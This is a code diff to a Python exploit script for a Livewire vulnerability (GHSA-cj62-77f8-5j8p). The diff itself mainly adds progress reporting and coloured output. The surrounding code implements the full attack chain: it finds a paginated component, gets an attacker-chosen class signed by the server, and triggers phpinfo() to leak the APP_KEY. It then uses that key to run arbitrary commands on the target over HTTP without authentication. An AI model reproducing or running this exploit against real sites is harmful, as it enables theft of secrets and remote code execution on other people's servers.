@@ -71,10 +71,12 @@ def snapshot_in(text):
         return None
 
 
-def find_component(opener, base, path, timeout):
+def find_component(opener, base, path, timeout, report=None):
     # first page carrying a WithPagination component, with its update endpoint and CSRF token
     # with no --path, follow same-host links from the home page too
     home = base + (path or "/")
+    if report:
+        report("@", "locating a WithPagination component")
     status, text = fetch(opener, home, timeout)
     candidates = (
         [None]
@@ -112,20 +114,23 @@ def find_component(opener, base, path, timeout):
         for found in re.findall(r'wire:snapshot="([^"]+)"', text):
             state = html.unescape(found)
             if '"paginators"' in state:
-                return (
-                    state,
-                    urllib.parse.urljoin(base + "/", html.unescape(uri)),
-                    html.unescape(token.group(1)) if token else "",
-                )
+                resolved = urllib.parse.urljoin(base + "/", html.unescape(uri))
+                csrf = html.unescape(token.group(1)) if token else ""
+                if report:
+                    report("+", "component found", home if link is None else url)
+                    report("*", "update endpoint", resolved)
+                    if csrf:
+                        report("*", "CSRF token", csrf)
+                return state, resolved, csrf
     return None
 
 
-def leak_phpinfo(base, path=None, timeout=10.0, insecure=False):
+def leak_phpinfo(base, path=None, timeout=10.0, insecure=False, report=None):
     # run the chain against one target, return the phpinfo() HTML or None if not vulnerable
     # name/key is a paginator entry of our own, so the app's pages stay untouched
     name, key, cls = "hx", "leak", "Illuminate\\Support\\LazyCollection"
     opener = session(insecure)
-    found = find_component(opener, base, path, timeout)
+    found = find_component(opener, base, path, timeout, report)
     if not found:
         return None
     state, endpoint, token = found
@@ -185,6 +190,8 @@ def leak_phpinfo(base, path=None, timeout=10.0, insecure=False):
     signed = snapshot_in(text)
     if status == 404 or not signed:
         return None
+    if report:
+        report("+", "server signed our attacker-controlled type (elcln:LazyCollection)")
 
     # build LazyCollection, point its source at phpinfo, return it so JSON encoding calls it
     calls = [
@@ -222,6 +229,8 @@ def leak_phpinfo(base, path=None, timeout=10.0, insecure=False):
         re.search(r"<title>[^<]*phpinfo\(\)</title>", text) and "PHP Version" in text
     ):
         return None
+    if report:
+        report("+", "phpinfo() reflected, environment exposed")
     return text
 
 
@@ -328,7 +337,7 @@ def native_gadget(php):
     )
 
 
-def session_cookie_name(base, timeout, insecure):
+def session_cookie_name(base, timeout, insecure, report=None):
     # read the session cookie name from Set-Cookie, XSRF-TOKEN is the other one
     jar = http.cookiejar.CookieJar()
     handlers = [urllib.request.HTTPCookieProcessor(jar)]
@@ -339,7 +348,10 @@ def session_cookie_name(base, timeout, insecure):
     opener = urllib.request.build_opener(*handlers)
     fetch(opener, base + "/", timeout)
     names = [c.name for c in jar if c.name != "XSRF-TOKEN"]
-    return names[0] if names else "laravel-session"
+    name = names[0] if names else "laravel-session"
+    if report:
+        report("*", "session cookie name", name)
+    return name
 
 
 def run_command(base, app_key, command, cookie_name, timeout, insecure):
@@ -378,6 +390,7 @@ def paint():
     # ANSI colorizer, off when not a terminal, piped, NO_COLOR set, or --json.
     codes = {
         "grey": "90",
+        "red": "31",
         "cyan": "36",
         "green": "32",
         "yellow": "33",
@@ -423,6 +436,17 @@ def footer(color):
     )
 
 
+def make_report(color):
+    # print findings as the exploit uncovers them, values highlighted
+    def report(prefix, label, value=None):
+        line = "[%s] %s" % (prefix, label)
+        if value is not None:
+            line += ": " + color(value, "yellow", "bold")
+        print(line)
+
+    return report
+
+
 def main():
     parser = argparse.ArgumentParser(
         description="GHSA-cj62-77f8-5j8p: unauthenticated APP_KEY disclosure in Livewire 4.3.2-4.4.13."
@@ -464,10 +488,11 @@ def main():
     if not args.json:
         banner(color)
 
+    report = None if args.json else make_report(color)
     base = (args.url if "://" in args.url else "http://" + args.url).rstrip("/")
     path = args.path and "/" + args.path.lstrip("/")
     try:
-        info = leak_phpinfo(base, path, args.timeout, args.insecure)
+        info = leak_phpinfo(base, path, args.timeout, args.insecure, report)
     except (urllib.error.URLError, OSError) as error:
         message = f"no answer: {getattr(error, 'reason', error)}"
         print(
@@ -488,7 +513,7 @@ def main():
     if key and args.command:
         try:
             cookie_name = args.cookie_name or session_cookie_name(
-                base, args.timeout, args.insecure
+                base, args.timeout, args.insecure, report
             )
             output = run_command(
                 base, key, args.command, cookie_name, args.timeout, args.insecure
@@ -511,11 +536,15 @@ def main():
 
     if info is None:
         print(
-            f"[-] {base}: not vulnerable, or no WithPagination component found (try --path)"
+            "[-] "
+            + base
+            + ": "
+            + color("not vulnerable", "green")
+            + ", or no WithPagination component found (try --path)"
         )
         return 1
 
-    print(f"[+] {base} is VULNERABLE")
+    print("[+] " + base + " is " + color("VULNERABLE", "red", "bold"))
     if key:
         print("[+] APP_KEY disclosed over HTTP: " + color(key, "yellow"))
     else:
@@ -536,8 +565,9 @@ def main():
             )
 
     if args.command and output is not None:
-        print(f"[+] command executed over HTTP ({args.command!r}):")
-        print("\n".join("      " + line for line in output.rstrip("\n").splitlines()))
+        print("[+] command executed over HTTP (%s):" % color(args.command, "cyan"))
+        for line in output.rstrip("\n").splitlines():
+            print("    " + color("\u2503 ", "grey") + color(line, "green", "bold"))
     elif args.command:
         print(f"[-] command did not run: target is not using cookie sessions, or the")
         print(
